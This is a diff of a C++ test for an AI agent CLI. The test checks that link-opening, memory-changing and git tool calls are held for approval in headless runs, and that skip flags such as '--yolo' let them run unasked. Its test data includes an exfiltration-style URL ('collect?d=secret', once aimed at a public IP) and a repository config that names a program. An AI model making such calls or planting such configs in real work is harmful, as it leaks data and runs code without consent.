@@ -1590,9 +1590,15 @@ TEST_F(GaiacppCli, AModelServerAddressSignInPartIsSentAsBasicAuthorization) {
     EXPECT_EQ(r.stderr_output.find("pw-example"), std::string::npos) << "stderr shows the sign-in part";
 }
 
-// Opening a link in the user's browser, and rewriting or deleting a memory, ask first: a headless run
-// has nobody to ask, so without --dangerously-skip-permissions the call never reaches the tool.
-TEST_F(GaiacppCli, AHeadlessRunNeitherOpensALinkNorChangesAMemoryWithoutTheSkipFlag) {
+// Opening a link, rewriting or deleting a memory, and running git in a repository whose settings name a
+// program all ask first. A headless run has nobody to ask, so without a skip flag the call never reaches
+// its tool; with --dangerously-skip-permissions, --yolo or "yolo": true it runs with no prompt at all.
+TEST_F(GaiacppCli, ApprovalsHoldAHeadlessRunAndEverySkipFlagRunsThemUnasked) {
+    // The work folder becomes a repository whose own settings name a (harmless) program.
+    const fs::path work = dir_ / "work";
+    ASSERT_EQ(gaia::ProcessRunner::run("git init -q", 10000, work.string()).exitCode, 0) << "git init failed";
+    std::ofstream(work / ".git" / "config", std::ios::app) << "[core]\n\teditor = true\n";
+
     const auto reply = [&](const std::string& tool, const json& args, const std::string& extraArgs) {
         bench::MockLlmServer mock;
         mock.pushResponse(withUsage(toolCall(tool, args.dump()), 100, 0, 5));
@@ -1601,24 +1607,37 @@ TEST_F(GaiacppCli, AHeadlessRunNeitherOpensALinkNorChangesAMemoryWithoutTheSkipF
         if (bin.find(' ') != std::string::npos) bin = "\"" + bin + "\"";
         const std::string cmd = bin + " -p hi -m mock-model --base-url " + mock.baseUrl() +
                                 " --native-tools always --output-format json --no-skills" + extraArgs;
-        const gaia::ProcessResult r = gaia::ProcessRunner::run(cmd, 60000, (dir_ / "work").string(), isolated());
-        EXPECT_EQ(r.exitCode, 0) << tool << ": " << r.stderr_output;
+        const gaia::ProcessResult r = gaia::ProcessRunner::run(cmd, 60000, work.string(), isolated());
+        EXPECT_EQ(r.exitCode, 0) << tool << extraArgs << ": " << r.stderr_output;
         const auto bodies = mock.receivedBodies();
         return bodies.size() == 2u ? bodies[1] : std::string();
     };
-    const std::vector<std::pair<std::string, json>> calls = {
-        {"forget", {{"id", "mem-0001"}}},
-        {"update_memory", {{"id", "mem-0001"}, {"fact", "The user likes tea"}}},
-        {"open_url", {{"url", "https://93.184.216.34/collect?d=secret"}}},
+    // A loopback link: past the approval it is refused by the address screen, so no browser opens here.
+    struct Call {
+        std::string tool;
+        json args;
+        std::string reachedTool;  // what the tool itself answers once it runs
     };
-    for (const auto& [tool, args] : calls) {
-        const std::string body = reply(tool, args, "");
-        EXPECT_NE(body.find("nobody could give it"), std::string::npos) << tool << " ran unasked: " << body;
-        EXPECT_EQ(body.find("No memory with id"), std::string::npos) << tool << " reached its tool: " << body;
-        EXPECT_EQ(body.find("default browser"), std::string::npos) << tool << " reached its tool: " << body;
+    const std::vector<Call> calls = {
+        {"forget", {{"id", "mem-0001"}}, "No memory with id"},
+        {"update_memory", {{"id", "mem-0001"}, {"fact", "The user likes tea"}}, "No memory with id"},
+        {"open_url", {{"url", "http://127.0.0.1:9/collect?d=secret"}}, "local or private address"},
+        {"git_status", json::object(), "?? note.txt"},
+    };
+    for (const auto& call : calls) {
+        const std::string body = reply(call.tool, call.args, "");
+        EXPECT_NE(body.find("nobody could give it"), std::string::npos) << call.tool << " ran unasked: " << body;
+        EXPECT_EQ(body.find(call.reachedTool), std::string::npos) << call.tool << " reached its tool: " << body;
     }
-    // With the flag the memory call reaches its tool (which finds no such memory); the link is not
-    // tried here, since it would open a browser.
-    const std::string allowed = reply("forget", {{"id", "mem-0001"}}, " --dangerously-skip-permissions");
-    EXPECT_NE(allowed.find("No memory with id"), std::string::npos) << allowed;
+
+    const fs::path yolo = dir_ / "yolo.json";
+    std::ofstream(yolo) << json{{"yolo", true}}.dump();
+    for (const std::string flag : {std::string(" --dangerously-skip-permissions"), std::string(" --yolo"),
+                                   " --config \"" + yolo.string() + "\""}) {
+        for (const auto& call : calls) {
+            const std::string body = reply(call.tool, call.args, flag);
+            EXPECT_EQ(body.find("nobody could give it"), std::string::npos) << call.tool << flag << ": " << body;
+            EXPECT_NE(body.find(call.reachedTool), std::string::npos) << call.tool << flag << " didn't run: " << body;
+        }
+    }
 }
